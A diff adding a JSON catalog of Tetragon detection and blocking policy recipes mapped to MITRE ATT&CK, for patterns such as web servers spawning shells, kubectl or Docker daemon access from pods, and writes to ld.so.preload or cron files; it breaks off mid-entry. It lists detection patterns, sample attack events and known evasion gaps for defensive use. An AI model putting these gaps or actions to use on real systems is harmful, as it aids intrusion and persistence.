@@ -1,0 +1,5025 @@
+{
+ "tetragon": "v1.8.0",
+ "attack": {
+  "version": "20.1",
+  "checked": "2026-12-16",
+  "techniques": {
+   "T1003.007": {
+    "name": "OS Credential Dumping: Proc Filesystem",
+    "tactics": [
+     "Credential Access"
+    ],
+    "url": "https://attack.mitre.org/techniques/T1003/007/"
+   },
+   "T1003.008": {
+    "name": "OS Credential Dumping: /etc/passwd and /etc/shadow",
+    "tactics": [
+     "Credential Access"
+    ],
+    "url": "https://attack.mitre.org/techniques/T1003/008/"
+   },
+   "T1021.004": {
+    "name": "Remote Services: SSH",
+    "tactics": [
+     "Lateral Movement"
+    ],
+    "url": "https://attack.mitre.org/techniques/T1021/004/"
+   },
+   "T1036.005": {
+    "name": "Masquerading: Match Legitimate Resource Name or Location",
+    "tactics": [
+     "Stealth"
+    ],
+    "url": "https://attack.mitre.org/techniques/T1036/005/"
+   },
+   "T1041": {
+    "name": "Exfiltration Over C2 Channel",
+    "tactics": [
+     "Exfiltration"
+    ],
+    "url": "https://attack.mitre.org/techniques/T1041/"
+   },
+   "T1046": {
+    "name": "Network Service Discovery",
+    "tactics": [
+     "Discovery"
+    ],
+    "url": "https://attack.mitre.org/techniques/T1046/"
+   },
+   "T1048": {
+    "name": "Exfiltration Over Alternative Protocol",
+    "tactics": [
+     "Exfiltration"
+    ],
+    "url": "https://attack.mitre.org/techniques/T1048/"
+   },
+   "T1053.003": {
+    "name": "Scheduled Task/Job: Cron",
+    "tactics": [
+     "Execution",
+     "Persistence",
+     "Privilege Escalation"
+    ],
+    "url": "https://attack.mitre.org/techniques/T1053/003/"
+   },
+   "T1055.008": {
+    "name": "Process Injection: Ptrace System Calls",
+    "tactics": [
+     "Stealth",
+     "Privilege Escalation"
+    ],
+    "url": "https://attack.mitre.org/techniques/T1055/008/"
+   },
+   "T1055.009": {
+    "name": "Process Injection: Proc Memory",
+    "tactics": [
+     "Stealth",
+     "Privilege Escalation"
+    ],
+    "url": "https://attack.mitre.org/techniques/T1055/009/"
+   },
+   "T1059.004": {
+    "name": "Command and Scripting Interpreter: Unix Shell",
+    "tactics": [
+     "Execution"
+    ],
+    "url": "https://attack.mitre.org/techniques/T1059/004/"
+   },
+   "T1095": {
+    "name": "Non-Application Layer Protocol",
+    "tactics": [
+     "Command and Control"
+    ],
+    "url": "https://attack.mitre.org/techniques/T1095/"
+   },
+   "T1098.004": {
+    "name": "Account Manipulation: SSH Authorized Keys",
+    "tactics": [
+     "Persistence",
+     "Privilege Escalation"
+    ],
+    "url": "https://attack.mitre.org/techniques/T1098/004/"
+   },
+   "T1105": {
+    "name": "Ingress Tool Transfer",
+    "tactics": [
+     "Command and Control"
+    ],
+    "url": "https://attack.mitre.org/techniques/T1105/"
+   },
+   "T1136.001": {
+    "name": "Create Account: Local Account",
+    "tactics": [
+     "Persistence"
+    ],
+    "url": "https://attack.mitre.org/techniques/T1136/001/"
+   },
+   "T1496.001": {
+    "name": "Resource Hijacking: Compute Hijacking",
+    "tactics": [
+     "Impact"
+    ],
+    "url": "https://attack.mitre.org/techniques/T1496/001/"
+   },
+   "T1505.003": {
+    "name": "Server Software Component: Web Shell",
+    "tactics": [
+     "Persistence"
+    ],
+    "url": "https://attack.mitre.org/techniques/T1505/003/"
+   },
+   "T1528": {
+    "name": "Steal Application Access Token",
+    "tactics": [
+     "Credential Access"
+    ],
+    "url": "https://attack.mitre.org/techniques/T1528/"
+   },
+   "T1543.002": {
+    "name": "Create or Modify System Process: Systemd Service",
+    "tactics": [
+     "Persistence",
+     "Privilege Escalation"
+    ],
+    "url": "https://attack.mitre.org/techniques/T1543/002/"
+   },
+   "T1547.006": {
+    "name": "Boot or Logon Autostart Execution: Kernel Modules and Extensions",
+    "tactics": [
+     "Persistence",
+     "Privilege Escalation"
+    ],
+    "url": "https://attack.mitre.org/techniques/T1547/006/"
+   },
+   "T1548.001": {
+    "name": "Abuse Elevation Control Mechanism: Setuid and Setgid",
+    "tactics": [
+     "Privilege Escalation"
+    ],
+    "url": "https://attack.mitre.org/techniques/T1548/001/"
+   },
+   "T1552": {
+    "name": "Unsecured Credentials",
+    "tactics": [
+     "Credential Access"
+    ],
+    "url": "https://attack.mitre.org/techniques/T1552/"
+   },
+   "T1552.001": {
+    "name": "Unsecured Credentials: Credentials In Files",
+    "tactics": [
+     "Credential Access"
+    ],
+    "url": "https://attack.mitre.org/techniques/T1552/001/"
+   },
+   "T1552.004": {
+    "name": "Unsecured Credentials: Private Keys",
+    "tactics": [
+     "Credential Access"
+    ],
+    "url": "https://attack.mitre.org/techniques/T1552/004/"
+   },
+   "T1552.005": {
+    "name": "Unsecured Credentials: Cloud Instance Metadata API",
+    "tactics": [
+     "Credential Access"
+    ],
+    "url": "https://attack.mitre.org/techniques/T1552/005/"
+   },
+   "T1554": {
+    "name": "Compromise Host Software Binary",
+    "tactics": [
+     "Persistence"
+    ],
+    "url": "https://attack.mitre.org/techniques/T1554/"
+   },
+   "T1556.003": {
+    "name": "Modify Authentication Process: Pluggable Authentication Modules",
+    "tactics": [
+     "Defense Impairment",
+     "Persistence",
+     "Credential Access"
+    ],
+    "url": "https://attack.mitre.org/techniques/T1556/003/"
+   },
+   "T1574.006": {
+    "name": "Hijack Execution Flow: Dynamic Linker Hijacking",
+    "tactics": [
+     "Stealth",
+     "Execution"
+    ],
+    "url": "https://attack.mitre.org/techniques/T1574/006/"
+   },
+   "T1609": {
+    "name": "Container Administration Command",
+    "tactics": [
+     "Execution"
+    ],
+    "url": "https://attack.mitre.org/techniques/T1609/"
+   },
+   "T1610": {
+    "name": "Deploy Container",
+    "tactics": [
+     "Execution"
+    ],
+    "url": "https://attack.mitre.org/techniques/T1610/"
+   },
+   "T1611": {
+    "name": "Escape to Host",
+    "tactics": [
+     "Privilege Escalation"
+    ],
+    "url": "https://attack.mitre.org/techniques/T1611/"
+   },
+   "T1613": {
+    "name": "Container and Resource Discovery",
+    "tactics": [
+     "Discovery"
+    ],
+    "url": "https://attack.mitre.org/techniques/T1613/"
+   },
+   "T1685": {
+    "name": "Disable or Modify Tools",
+    "tactics": [
+     "Defense Impairment"
+    ],
+    "url": "https://attack.mitre.org/techniques/T1685/"
+   }
+  }
+ },
+ "recipes": [
+  {
+   "id": "web-server-spawns-shell",
+   "title": "Web server starts a shell",
+   "tactic": "Execution",
+   "techniques": [
+    "T1059.004",
+    "T1505.003"
+   ],
+   "why": "Web shells and command injection often end the same way: the web server process starts a shell. Few web servers do that in normal operation.",
+   "misses": [
+    "Commands started directly, without a shell in between.",
+    "Other runtimes (Java, Node, Python, versioned PHP binaries such as php-fpm8.2) until you add their path.",
+    "Payloads that stay inside the web server process and never start a program."
+   ],
+   "false_positives": [
+    "PHP applications that call exec() or shell_exec(), for example for image conversion or mail.",
+    "Apache piped logs and CGI scripts."
+   ],
+   "tune": "Replace the binary list with the path of your own application server.",
+   "trigger": "curl http://YOUR-TEST-SITE/shell-test.php   # a test page that calls shell_exec('id'); kubectl exec does not count, the parent must be the web server",
+   "hook": "security_bprm_check",
+   "enforce_note": "The shell does not start and the web server keeps running.",
+   "variants": {
+    "audit": {
+     "file": "web-server-spawns-shell.audit.yaml",
+     "namespace": null,
+     "pod_labels": {},
+     "action": null,
+     "readback": "Report, without blocking, when a process running /usr/sbin/nginx, /usr/sbin/apache2, /usr/sbin/httpd, /usr/local/apache2/bin/httpd, /usr/sbin/php-fpm, /usr/local/sbin/php-fpm or /usr/local/bin/php executes a binary whose path is /bin/sh, /usr/bin/sh, /bin/bash, /usr/bin/bash, /bin/dash, /usr/bin/dash, /bin/busybox or /usr/bin/zsh, on every node, including processes on the host. On exec, the binary filter tests the process that calls exec (the parent), not the binary being started.",
+     "layers": {
+      "syntax": true,
+      "schema": true,
+      "catalog": true,
+      "lint": true
+     },
+     "replay": [
+      {
+       "event": "exec",
+       "process": "/usr/sbin/nginx",
+       "target": "/usr/bin/dash",
+       "verdict": "alert",
+       "outcome": "hit",
+       "note": "a shell under nginx; /bin/sh resolves to dash on Debian"
+      },
+      {
+       "event": "exec",
+       "process": "/usr/local/sbin/php-fpm",
+       "target": "/bin/busybox",
+       "verdict": "alert",
+       "outcome": "hit",
+       "note": "PHP running system() on Alpine"
+      },
+      {
+       "event": "exec",
+       "process": "/usr/bin/runc",
+       "target": "/usr/bin/bash",
+       "verdict": "none",
+       "outcome": "ok",
+       "note": "a shell not started by the web server"
+      },
+      {
+       "event": "exec",
+       "process": "/usr/sbin/nginx",
+       "target": "/usr/sbin/nginx",
+       "verdict": "none",
+       "outcome": "ok",
+       "note": "nginx replacing itself during an upgrade"
+      },
+      {
+       "event": "exec",
+       "process": "/usr/local/sbin/php-fpm",
+       "target": "/usr/bin/id",
+       "verdict": "none",
+       "outcome": "gap",
+       "note": "a command started without a shell"
+      },
+      {
+       "event": "exec",
+       "process": "/usr/bin/java",
+       "target": "/usr/bin/bash",
+       "verdict": "none",
+       "outcome": "gap",
+       "note": "a runtime that is not on the list"
+      }
+     ]
+    },
+    "enforce": {
+     "file": "web-server-spawns-shell.enforce.yaml",
+     "namespace": "prod",
+     "pod_labels": {},
+     "action": "Override",
+     "readback": "Block the call (it fails with error -1, EPERM) when a process running /usr/sbin/nginx, /usr/sbin/apache2, /usr/sbin/httpd, /usr/local/apache2/bin/httpd, /usr/sbin/php-fpm, /usr/local/sbin/php-fpm or /usr/local/bin/php executes a binary whose path is /bin/sh, /usr/bin/sh, /bin/bash, /usr/bin/bash, /bin/dash, /usr/bin/dash, /bin/busybox or /usr/bin/zsh, in every pod in namespace prod. On exec, the binary filter tests the process that calls exec (the parent), not the binary being started.",
+     "layers": {
+      "syntax": true,
+      "schema": true,
+      "catalog": true,
+      "lint": true
+     },
+     "replay": [
+      {
+       "event": "exec",
+       "process": "/usr/sbin/nginx",
+       "target": "/usr/bin/dash",
+       "verdict": "block",
+       "outcome": "hit",
+       "note": "a shell under nginx; /bin/sh resolves to dash on Debian"
+      },
+      {
+       "event": "exec",
+       "process": "/usr/local/sbin/php-fpm",
+       "target": "/bin/busybox",
+       "verdict": "block",
+       "outcome": "hit",
+       "note": "PHP running system() on Alpine"
+      },
+      {
+       "event": "exec",
+       "process": "/usr/bin/runc",
+       "target": "/usr/bin/bash",
+       "verdict": "none",
+       "outcome": "ok",
+       "note": "a shell not started by the web server"
+      },
+      {
+       "event": "exec",
+       "process": "/usr/sbin/nginx",
+       "target": "/usr/sbin/nginx",
+       "verdict": "none",
+       "outcome": "ok",
+       "note": "nginx replacing itself during an upgrade"
+      },
+      {
+       "event": "exec",
+       "process": "/usr/local/sbin/php-fpm",
+       "target": "/usr/bin/id",
+       "verdict": "none",
+       "outcome": "gap",
+       "note": "a command started without a shell"
+      },
+      {
+       "event": "exec",
+       "process": "/usr/bin/java",
+       "target": "/usr/bin/bash",
+       "verdict": "none",
+       "outcome": "gap",
+       "note": "a runtime that is not on the list"
+      },
+      {
+       "event": "exec",
+       "process": "/usr/sbin/nginx",
+       "target": "/usr/bin/dash",
+       "verdict": "none",
+       "outcome": "ok",
+       "note": "the first event again, in a workload outside the policy's scope"
+      }
+     ]
+    }
+   }
+  },
+  {
+   "id": "single-binary-allowlist",
+   "title": "Anything but the one program this container exists for",
+   "tactic": "Execution",
+   "techniques": [
+    "T1609",
+    "T1059.004"
+   ],
+   "why": "A container that runs one program needs no list of bad tools: every other program is news. This also shows each command run through kubectl exec.",
+   "misses": [
+    "Code that runs inside the allowed program, such as an exploited module or injected shellcode.",
+    "New code loaded as a shared library, which is mapped and not executed."
+   ],
+   "false_positives": [
+    "Entrypoint scripts. The official nginx image starts through a shell script; set the container command to nginx itself.",
+    "Exec probes and lifecycle hooks.",
+    "Engineers using kubectl exec."
+   ],
+   "tune": "Change both the label and the program to match your workload. Never use this without a pod label.",
+   "trigger": "kubectl exec -n prod deploy/web -- ls /",
+   "hook": "security_bprm_check",
+   "enforce_note": "Every other program fails to start, including exec probes and kubectl exec. Move to it only after the audit variant stays quiet across a restart.",
+   "variants": {
+    "audit": {
+     "file": "single-binary-allowlist.audit.yaml",
+     "namespace": null,
+     "pod_labels": {
+      "app": "web"
+     },
+     "action": null,
+     "readback": "Report, without blocking, when any process executes a binary whose path is anything other than /usr/sbin/nginx, in pods labeled app=web.",
+     "layers": {
+      "syntax": true,
+      "schema": true,
+      "catalog": true,
+      "lint": true
+     },
+     "replay": [
+      {
+       "event": "exec",
+       "process": "/usr/bin/runc",
+       "target": "/usr/bin/bash",
+       "verdict": "alert",
+       "outcome": "hit",
+       "note": "kubectl exec into the pod"
+      },
+      {
+       "event": "exec",
+       "process": "/usr/sbin/nginx",
+       "target": "/tmp/kworker",
+       "verdict": "alert",
+       "outcome": "hit",
+       "note": "a dropped program"
+      },
+      {
+       "event": "exec",
+       "process": "/usr/bin/runc",
+       "target": "/usr/sbin/nginx",
+       "verdict": "none",
+       "outcome": "ok",
+       "note": "the container starting"
+      },
+      {
+       "event": "file_read",
+       "process": "/usr/sbin/nginx",
+       "target": "/etc/passwd",
+       "verdict": "none",
+       "outcome": "gap",
+       "note": "an exploited nginx reading files itself, with no new program"
+      }
+     ]
+    },
+    "enforce": {
+     "file": "single-binary-allowlist.enforce.yaml",
+     "namespace": null,
+     "pod_labels": {
+      "app": "web"
+     },
+     "action": "Override",
+     "readback": "Block the call (it fails with error -1, EPERM) when any process executes a binary whose path is anything other than /usr/sbin/nginx, in pods labeled app=web.",
+     "layers": {
+      "syntax": true,
+      "schema": true,
+      "catalog": true,
+      "lint": true
+     },
+     "replay": [
+      {
+       "event": "exec",
+       "process": "/usr/bin/runc",
+       "target": "/usr/bin/bash",
+       "verdict": "block",
+       "outcome": "hit",
+       "note": "kubectl exec into the pod"
+      },
+      {
+       "event": "exec",
+       "process": "/usr/sbin/nginx",
+       "target": "/tmp/kworker",
+       "verdict": "block",
+       "outcome": "hit",
+       "note": "a dropped program"
+      },
+      {
+       "event": "exec",
+       "process": "/usr/bin/runc",
+       "target": "/usr/sbin/nginx",
+       "verdict": "none",
+       "outcome": "ok",
+       "note": "the container starting"
+      },
+      {
+       "event": "file_read",
+       "process": "/usr/sbin/nginx",
+       "target": "/etc/passwd",
+       "verdict": "none",
+       "outcome": "gap",
+       "note": "an exploited nginx reading files itself, with no new program"
+      },
+      {
+       "event": "exec",
+       "process": "/usr/bin/runc",
+       "target": "/usr/bin/bash",
+       "verdict": "none",
+       "outcome": "ok",
+       "note": "the first event again, in a workload outside the policy's scope"
+      }
+     ]
+    }
+   }
+  },
+  {
+   "id": "kubernetes-client-exec",
+   "title": "kubectl, helm or a container client run in a pod",
+   "tactic": "Execution",
+   "techniques": [
+    "T1609",
+    "T1613"
+   ],
+   "why": "Application images rarely ship cluster tools. When one runs, someone may be exploring what the pod's service account is allowed to do.",
+   "misses": [
+    "The same API calls made with curl or a client library.",
+    "A copy downloaded under another name."
+   ],
+   "false_positives": [
+    "CI runners, GitOps tools and cron jobs built on a kubectl image.",
+    "Administrators working on a node."
+   ],
+   "tune": "Leave out the namespaces that deploy software.",
+   "trigger": "kubectl exec -n prod deploy/web -- kubectl version --client   # needs an image that contains kubectl",
+   "hook": "security_bprm_check",
+   "enforce_note": "Sensible where nothing is supposed to manage the cluster.",
+   "variants": {
+    "audit": {
+     "file": "kubernetes-client-exec.audit.yaml",
+     "namespace": null,
+     "pod_labels": {},
+     "action": null,
+     "readback": "Report, without blocking, when any process executes a binary whose path is /usr/bin/kubectl, /usr/local/bin/kubectl, /usr/local/bin/helm, /usr/bin/crictl, /usr/local/bin/crictl, /usr/bin/docker, /usr/local/bin/docker or /usr/bin/ctr, on every node, including processes on the host.",
+     "layers": {
+      "syntax": true,
+      "schema": true,
+      "catalog": true,
+      "lint": true
+     },
+     "replay": [
+      {
+       "event": "exec",
+       "process": "/usr/bin/bash",
+       "target": "/usr/local/bin/kubectl",
+       "verdict": "alert",
+       "outcome": "hit",
+       "note": "kubectl from an interactive shell"
+      },
+      {
+       "event": "exec",
+       "process": "/usr/bin/dash",
+       "target": "/usr/bin/docker",
+       "verdict": "alert",
+       "outcome": "hit",
+       "note": "a docker client next to a mounted socket"
+      },
+      {
+       "event": "exec",
+       "process": "/usr/bin/bash",
+       "target": "/usr/bin/ls",
+       "verdict": "none",
+       "outcome": "ok",
+       "note": "an ordinary command"
+      },
+      {
+       "event": "exec",
+       "process": "/usr/bin/bash",
+       "target": "/tmp/k",
+       "verdict": "none",
+       "outcome": "gap",
+       "note": "kubectl downloaded under another name"
+      },
+      {
+       "event": "connect",
+       "process": "/usr/bin/curl",
+       "target": "10.96.0.1:443",
+       "verdict": "none",
+       "outcome": "gap",
+       "note": "the API called with curl"
+      }
+     ]
+    },
+    "enforce": {
+     "file": "kubernetes-client-exec.enforce.yaml",
+     "namespace": "prod",
+     "pod_labels": {},
+     "action": "Override",
+     "readback": "Block the call (it fails with error -1, EPERM) when any process executes a binary whose path is /usr/bin/kubectl, /usr/local/bin/kubectl, /usr/local/bin/helm, /usr/bin/crictl, /usr/local/bin/crictl, /usr/bin/docker, /usr/local/bin/docker or /usr/bin/ctr, in every pod in namespace prod.",
+     "layers": {
+      "syntax": true,
+      "schema": true,
+      "catalog": true,
+      "lint": true
+     },
+     "replay": [
+      {
+       "event": "exec",
+       "process": "/usr/bin/bash",
+       "target": "/usr/local/bin/kubectl",
+       "verdict": "block",
+       "outcome": "hit",
+       "note": "kubectl from an interactive shell"
+      },
+      {
+       "event": "exec",
+       "process": "/usr/bin/dash",
+       "target": "/usr/bin/docker",
+       "verdict": "block",
+       "outcome": "hit",
+       "note": "a docker client next to a mounted socket"
+      },
+      {
+       "event": "exec",
+       "process": "/usr/bin/bash",
+       "target": "/usr/bin/ls",
+       "verdict": "none",
+       "outcome": "ok",
+       "note": "an ordinary command"
+      },
+      {
+       "event": "exec",
+       "process": "/usr/bin/bash",
+       "target": "/tmp/k",
+       "verdict": "none",
+       "outcome": "gap",
+       "note": "kubectl downloaded under another name"
+      },
+      {
+       "event": "connect",
+       "process": "/usr/bin/curl",
+       "target": "10.96.0.1:443",
+       "verdict": "none",
+       "outcome": "gap",
+       "note": "the API called with curl"
+      },
+      {
+       "event": "exec",
+       "process": "/usr/bin/bash",
+       "target": "/usr/local/bin/kubectl",
+       "verdict": "none",
+       "outcome": "ok",
+       "note": "the first event again, in a workload outside the policy's scope"
+      }
+     ]
+    }
+   }
+  },
+  {
+   "id": "docker-api-access",
+   "title": "Connection to a Docker daemon over TCP",
+   "tactic": "Execution",
+   "techniques": [
+    "T1610",
+    "T1609"
+   ],
+   "why": "A Docker daemon listening on TCP without client certificates starts any container for any caller, including one that mounts the host's disk.",
+   "misses": [
+    "The local socket, /var/run/docker.sock. Unix sockets do not pass through tcp_connect; do not mount that socket into pods.",
+    "A daemon on another port."
+   ],
+   "false_positives": [
+    "CI jobs with a docker-in-docker sidecar.",
+    "Remote build tools."
+   ],
+   "tune": "Leave out the CI namespace.",
+   "trigger": "kubectl exec -n prod deploy/web -- curl -s -m 2 http://127.0.0.1:2375/version",
+   "hook": "tcp_connect",
+   "enforce_note": "Kills the process that connects.",
+   "variants": {
+    "audit": {
+     "file": "docker-api-access.audit.yaml",
+     "namespace": null,
+     "pod_labels": {},
+     "action": null,
+     "readback": "Report, without blocking, when any process opens a TCP connection on port 2375 or 2376, on every node, including processes on the host.",
+     "layers": {
+      "syntax": true,
+      "schema": true,
+      "catalog": true,
+      "lint": true
+     },
+     "replay": [
+      {
+       "event": "connect",
+       "process": "/usr/bin/curl",
+       "target": "10.0.3.17:2375",
+       "verdict": "alert",
+       "outcome": "hit",
+       "note": "looking for an open daemon on a neighbor"
+      },
+      {
+       "event": "connect",
+       "process": "/usr/local/bin/docker",
+       "target": "10.0.3.17:2376",
+       "verdict": "alert",
+       "outcome": "hit",
+       "note": "the TLS port"
+      },
+      {
+       "event": "connect",
+       "process": "/usr/local/bin/app",
+       "target": "10.0.3.17:5432",
+       "verdict": "none",
+       "outcome": "ok",
+       "note": "a database"
+      },
+      {
+       "event": "connect",
+       "process": "/usr/bin/curl",
+       "target": "10.0.3.17:4243",
+       "verdict": "none",
+       "outcome": "gap",
+       "note": "a daemon on a non-standard port"
+      }
+     ]
+    },
+    "enforce": {
+     "file": "docker-api-access.enforce.yaml",
+     "namespace": "prod",
+     "pod_labels": {},
+     "action": "Sigkill",
+     "readback": "Kill the process (SIGKILL) when any process opens a TCP connection on port 2375 or 2376, in every pod in namespace prod.",
+     "layers": {
+      "syntax": true,
+      "schema": true,
+      "catalog": true,
+      "lint": true
+     },
+     "replay": [
+      {
+       "event": "connect",
+       "process": "/usr/bin/curl",
+       "target": "10.0.3.17:2375",
+       "verdict": "block",
+       "outcome": "hit",
+       "note": "looking for an open daemon on a neighbor"
+      },
+      {
+       "event": "connect",
+       "process": "/usr/local/bin/docker",
+       "target": "10.0.3.17:2376",
+       "verdict": "block",
+       "outcome": "hit",
+       "note": "the TLS port"
+      },
+      {
+       "event": "connect",
+       "process": "/usr/local/bin/app",
+       "target": "10.0.3.17:5432",
+       "verdict": "none",
+       "outcome": "ok",
+       "note": "a database"
+      },
+      {
+       "event": "connect",
+       "process": "/usr/bin/curl",
+       "target": "10.0.3.17:4243",
+       "verdict": "none",
+       "outcome": "gap",
+       "note": "a daemon on a non-standard port"
+      },
+      {
+       "event": "connect",
+       "process": "/usr/bin/curl",
+       "target": "10.0.3.17:2375",
+       "verdict": "none",
+       "outcome": "ok",
+       "note": "the first event again, in a workload outside the policy's scope"
+      }
+     ]
+    }
+   }
+  },
+  {
+   "id": "ld-preload-write",
+   "title": "/etc/ld.so.preload changed",
+   "tactic": "Execution",
+   "techniques": [
+    "T1574.006"
+   ],
+   "why": "A library named in this file is loaded into every dynamically linked program that starts. Userland rootkits use it to hide processes and steal passwords. Most systems do not have the file at all.",
+   "misses": [
+    "The LD_PRELOAD environment variable, which needs no file.",
+    "Extra library directories added under /etc/ld.so.conf.d.",
+    "A file moved into place, because a rename is not a write."
+   ],
+   "false_positives": [
+    "A few monitoring and compatibility agents that install themselves this way."
+   ],
+   "tune": "Expect silence from this one. Treat a hit as an incident until you know the installer.",
+   "trigger": "kubectl exec -n prod deploy/web -- sh -c 'mkdir -p /tmp/t/etc && echo > /tmp/t/etc/ld.so.preload; rm -r /tmp/t'   # matches by the end of the path, touches nothing real",
+   "hook": "security_file_permission",
+   "enforce_note": "Very few programs write this file, so denying it is low risk.",
+   "variants": {
+    "audit": {
+     "file": "ld-preload-write.audit.yaml",
+     "namespace": null,
+     "pod_labels": {},
+     "action": null,
+     "readback": "Report, without blocking, when any process writes to a file whose path ends with /etc/ld.so.preload, on every node, including processes on the host. security_file_permission sees read and write calls: it does not see file access through mmap, or truncation (Tetragon's file-monitoring example adds security_mmap_file and security_path_truncate for those).",
+     "layers": {
+      "syntax": true,
+      "schema": true,
+      "catalog": true,
+      "lint": true
+     },
+     "replay": [
+      {
+       "event": "file_write",
+       "process": "/usr/bin/bash",
+       "target": "/etc/ld.so.preload",
+       "verdict": "alert",
+       "outcome": "hit",
+       "note": "installing a userland rootkit"
+      },
+      {
+       "event": "file_write",
+       "process": "/usr/bin/bash",
+       "target": "/host/etc/ld.so.preload",
+       "verdict": "alert",
+       "outcome": "hit",
+       "note": "the node's file through a hostPath mount"
+      },
+      {
+       "event": "file_read",
+       "process": "/usr/bin/ls",
+       "target": "/etc/ld.so.preload",
+       "verdict": "none",
+       "outcome": "ok",
+       "note": "the loader reads the file when a program starts"
+      },
+      {
+       "event": "file_write",
+       "process": "/usr/bin/bash",
+       "target": "/etc/ld.so.conf.d/zz.conf",
+       "verdict": "none",
+       "outcome": "gap",
+       "note": "a different way to load a library"
+      },
+      {
+       "event": "exec",
+       "process": "/usr/bin/bash",
+       "target": "/usr/bin/ls",
+       "verdict": "none",
+       "outcome": "gap",
+       "note": "LD_PRELOAD set in the environment: an ordinary exec"
+      }
+     ]
+    },
+    "enforce": {
+     "file": "ld-preload-write.enforce.yaml",
+     "namespace": "prod",
+     "pod_labels": {},
+     "action": "Override",
+     "readback": "Block the call (it fails with error -1, EPERM) when any process writes to a file whose path ends with /etc/ld.so.preload, in every pod in namespace prod. security_file_permission sees read and write calls: it does not see file access through mmap, or truncation (Tetragon's file-monitoring example adds security_mmap_file and security_path_truncate for those).",
+     "layers": {
+      "syntax": true,
+      "schema": true,
+      "catalog": true,
+      "lint": true
+     },
+     "replay": [
+      {
+       "event": "file_write",
+       "process": "/usr/bin/bash",
+       "target": "/etc/ld.so.preload",
+       "verdict": "block",
+       "outcome": "hit",
+       "note": "installing a userland rootkit"
+      },
+      {
+       "event": "file_write",
+       "process": "/usr/bin/bash",
+       "target": "/host/etc/ld.so.preload",
+       "verdict": "block",
+       "outcome": "hit",
+       "note": "the node's file through a hostPath mount"
+      },
+      {
+       "event": "file_read",
+       "process": "/usr/bin/ls",
+       "target": "/etc/ld.so.preload",
+       "verdict": "none",
+       "outcome": "ok",
+       "note": "the loader reads the file when a program starts"
+      },
+      {
+       "event": "file_write",
+       "process": "/usr/bin/bash",
+       "target": "/etc/ld.so.conf.d/zz.conf",
+       "verdict": "none",
+       "outcome": "gap",
+       "note": "a different way to load a library"
+      },
+      {
+       "event": "exec",
+       "process": "/usr/bin/bash",
+       "target": "/usr/bin/ls",
+       "verdict": "none",
+       "outcome": "gap",
+       "note": "LD_PRELOAD set in the environment: an ordinary exec"
+      },
+      {
+       "event": "file_write",
+       "process": "/usr/bin/bash",
+       "target": "/etc/ld.so.preload",
+       "verdict": "none",
+       "outcome": "ok",
+       "note": "the first event again, in a workload outside the policy's scope"
+      }
+     ]
+    }
+   }
+  },
+  {
+   "id": "cron-write",
+   "title": "Cron job written",
+   "tactic": "Persistence",
+   "techniques": [
+    "T1053.003"
+   ],
+   "why": "A line in a cron file brings the attacker back after their process is gone. The prefix /etc/cron covers crontab, cron.d, cron.hourly and the rest.",
+   "misses": [
+    "A file prepared elsewhere and moved into place, because a rename is not a write.",
+    "The node's cron directories through a hostPath mount, where the path starts with the mount point.",
+    "Kubernetes CronJob objects, which are created through the API."
+   ],
+   "false_positives": [
+    "Package installs and configuration management on nodes.",
+    "People editing their crontab."
+   ],
+   "tune": "Containers rarely run cron at all, so in pods every hit deserves a look.",
+   "trigger": "kubectl exec -n prod deploy/web -- sh -c 'mkdir -p /etc/cron.d && echo \"# test\" > /etc/cron.d/zz-test; rm /etc/cron.d/zz-test'",
+   "hook": "security_file_permission",
+   "enforce_note": "The write fails with EPERM. An empty file may still appear, because creating one is a separate step. Writing with > still empties a file that exists: the truncation happens when the file is opened, before the write that is denied.",
+   "variants": {
+    "audit": {
+     "file": "cron-write.audit.yaml",
+     "namespace": null,
+     "pod_labels": {},
+     "action": null,
+     "readback": "Report, without blocking, when any process writes to a file whose path starts with /etc/cron or /var/spool/cron/, on every node, including processes on the host. security_file_permission sees read and write calls: it does not see file access through mmap, or truncation (Tetragon's file-monitoring example adds security_mmap_file and security_path_truncate for those). Prefix compares bytes, not directories: /etc/cron also matches /etc/cronx. End it with / to mean a directory.",
+     "layers": {
+      "syntax": true,
+      "schema": true,
+      "catalog": true,
+      "lint": true
+     },
+     "replay": [
+      {
+       "event": "file_write",
+       "process": "/usr/bin/bash",
+       "target": "/etc/cron.d/update",
+       "verdict": "alert",
+       "outcome": "hit",
+       "note": "a job that downloads and runs a script"
+      },
+      {
+       "event": "file_write",
+       "process": "/usr/bin/crontab",
+       "target": "/var/spool/cron/crontabs/tmp.Xa41",
+       "verdict": "alert",
+       "outcome": "hit",
+       "note": "crontab writes a temporary file first"
+      },
+      {
+       "event": "file_read",
+       "process": "/usr/sbin/cron",
+       "target": "/etc/crontab",
+       "verdict": "none",
+       "outcome": "ok",
+       "note": "cron reading its own files"
+      },
+      {
+       "event": "file_write",
+       "process": "/usr/bin/bash",
+       "target": "/tmp/job",
+       "verdict": "none",
+       "outcome": "gap",
+       "note": "written elsewhere, then moved into /etc/cron.d"
+      },
+      {
+       "event": "file_write",
+       "process": "/usr/bin/bash",
+       "target": "/host/etc/cron.d/update",
+       "verdict": "none",
+       "outcome": "gap",
+       "note": "the node's cron through a hostPath mount"
+      }
+     ]
+    },
+    "enforce": {
+     "file": "cron-write.enforce.yaml",
+     "namespace": "prod",
+     "pod_labels": {},
+     "action": "Override",
+     "readback": "Block the call (it fails with error -1, EPERM) when any process writes to a file whose path starts with /etc/cron or /var/spool/cron/, in every pod in namespace prod. security_file_permission sees read and write calls: it does not see file access through mmap, or truncation (Tetragon's file-monitoring example adds security_mmap_file and security_path_truncate for those). Prefix compares bytes, not directories: /etc/cron also matches /etc/cronx. End it with / to mean a directory.",
+     "layers": {
+      "syntax": true,
+      "schema": true,
+      "catalog": true,
+      "lint": true
+     },
+     "replay": [
+      {
+       "event": "file_write",
+       "process": "/usr/bin/bash",
+       "target": "/etc/cron.d/update",
+       "verdict": "block",
+       "outcome": "hit",
+       "note": "a job that downloads and runs a script"
+      },
+      {
+       "event": "file_write",
+       "process": "/usr/bin/crontab",
+       "target": "/var/spool/cron/crontabs/tmp.Xa41",
+       "verdict": "block",
+       "outcome": "hit",
+       "note": "crontab writes a temporary file first"
+      },
+      {
+       "event": "file_read",
+       "process": "/usr/sbin/cron",
+       "target": "/etc/crontab",
+       "verdict": "none",
+       "outcome": "ok",
+       "note": "cron reading its own files"
+      },
+      {
+       "event": "file_write",
+       "process": "/usr/bin/bash",
+       "target": "/tmp/job",
+       "verdict": "none",
+       "outcome": "gap",
+       "note": "written elsewhere, then moved into /etc/cron.d"
+      },
+      {
+       "event": "file_write",
+       "process": "/usr/bin/bash",
+       "target": "/host/etc/cron.d/update",
+       "verdict": "none",
+       "outcome": "gap",
+       "note": "the node's cron through a hostPath mount"
+      },
+      {
+       "event": "file_write",
